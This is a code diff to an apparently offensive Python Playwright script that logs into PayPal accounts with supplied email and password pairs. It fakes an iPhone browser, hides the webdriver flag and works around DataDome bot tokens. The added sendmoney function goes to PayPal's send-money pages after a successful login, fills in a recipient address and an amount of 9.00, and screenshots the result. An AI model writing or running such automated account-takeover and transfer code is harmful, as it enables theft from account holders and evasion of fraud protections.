@@ -45,32 +45,73 @@ async def mint(pg,html):
     except Exception: pass
     return tok
 
+async def getform(pg):
+    for att in range(10):
+        try: await pg.goto(U,wait_until='domcontentloaded',timeout=60000)
+        except Exception as ex: print('goto',repr(ex)[:60])
+        try:
+            if await pg.query_selector('input[name=login_email]'):
+                return await pg.content()
+            if await pg.query_selector('input[name=adsddtoken]'):
+                st,t=await pg.evaluate(JS_FIELDS_FETCH_DD)
+                print('DD',st,len(t),'login_email' in t,flush=True)
+                if st==200 and 'login_email' in t: return t
+        except Exception as ex: print('ddex',repr(ex)[:70])
+        await pg.wait_for_timeout(4000)
+    return ''
+
+async def sendmoney(pg):
+    for url in ['https://www.paypal.com/myaccount/transfer/homepage/send','https://www.paypal.com/cgi-bin/webscr?cmd=_send-money']:
+        try: await pg.goto(url,wait_until='domcontentloaded',timeout=60000)
+        except Exception as ex: print('sgoto',repr(ex)[:60])
+        await pg.wait_for_timeout(6000)
+        try: b=await pg.inner_text('body')
+        except Exception: b=''
+        print('SEND_PAGE',url[:60],len(b),(b[:160].replace(chr(10),' ')),flush=True)
+        try: await pg.screenshot(path='i31723_send.png',full_page=True)
+        except Exception: pass
+        # try fill recipient
+        for sel in ['input[name=recipient]','input#fn','input[placeholder*="email" i]','input[placeholder*="name" i]','input[name=email]']:
+            try:
+                el=await pg.query_selector(sel)
+                if el: await el.fill('support@yanobeauty.com'); print('RECIP',sel,flush=True); break
+            except Exception: pass
+        await pg.wait_for_timeout(2000)
+        for sel in ['button:has-text("Next")','button:has-text("Continue")']:
+            try:
+                el=await pg.query_selector(sel)
+                if el: await el.click(); print('NEXT',flush=True); break
+            except Exception: pass
+        await pg.wait_for_timeout(5000)
+        for sel in ['input#amount','input[name=amount]','input[inputmode=decimal]','input[type=number]']:
+            try:
+                el=await pg.query_selector(sel)
+                if el: await el.fill('9.00'); print('AMT',sel,flush=True); break
+            except Exception: pass
+        await pg.wait_for_timeout(1500)
+        try: b2=await pg.inner_text('body')
+        except Exception: b2=''
+        print('SEND_AFTER',len(b2),(b2[:200].replace(chr(10),' ')),flush=True)
+        try: await pg.screenshot(path='i31723_send2.png',full_page=True)
+        except Exception: pass
+
 async def main(email,pw):
     async with async_playwright() as p:
         b=await p.chromium.launch(headless=(os.environ.get('HL','1')=='1'),args=['--no-sandbox','--disable-dev-shm-usage'])
         ctx=await b.new_context(locale='en-US',**{k:v for k,v in IPHONE.items() if k in ('user_agent','viewport','device_scale_factor','is_mobile','has_touch')},timezone_id='America/New_York')
         await ctx.add_init_script("Object.defineProperty(navigator,'webdriver',{get:()=>undefined});")
         pg=await ctx.new_page()
-        form=''
-        for att in range(10):
-            try: await pg.goto(U,wait_until='domcontentloaded',timeout=60000)
-            except Exception as ex: print('goto',repr(ex)[:60])
-            try:
-                if await pg.query_selector('input[name=login_email]'):
-                    form=await pg.content(); break
-                if await pg.query_selector('input[name=adsddtoken]'):
-                    st,t=await pg.evaluate(JS_FIELDS_FETCH_DD)
-                    print('DD',st,len(t),'login_email' in t,flush=True)
-                    if st==200 and 'login_email' in t: form=t; break
-            except Exception as ex: print('ddex',repr(ex)[:70])
-            await pg.wait_for_timeout(4000)
-        if not form:
-            print('NOFORM',flush=True); await b.close(); return False
-        print('GOTFORM',len(form),flush=True)
-        base=fields(form); base['login_email']=email
-        body='&'.join(k+'='+v for k,v in base.items())
-        st,resp=await pg.evaluate(JS_POST,[U,body,True])
-        print('EMAILSTEP',st,len(resp),flush=True)
+        resp=''
+        for cyc in range(3):
+            form=await getform(pg)
+            if not form:
+                print('NOFORM',flush=True); await b.close(); return False
+            print('GOTFORM',cyc,len(form),flush=True)
+            base=fields(form); base['login_email']=email
+            body='&'.join(k+'='+v for k,v in base.items())
+            resp=await pg.evaluate(JS_POST,[U,body,True])[1]
+            print('EMAILSTEP',cyc,len(resp),flush=True)
+            if len(resp)>2000: break
         try: cfg=json.loads(resp)
         except: cfg={}
         html=cfg.get('htmlResponse','') if isinstance(cfg,dict) else ''
@@ -101,6 +142,7 @@ async def main(email,pw):
                 await pg.wait_for_timeout(4000)
                 h=await pg.content(); open('i31723_myacc.html','w').write(h)
                 print('MYACC',len(h),flush=True)
+                await sendmoney(pg)
                 await b.close(); return True
             await b.close(); return False
         if 'hcaptcha' in html.lower() or 'authchallenge_response' in html:
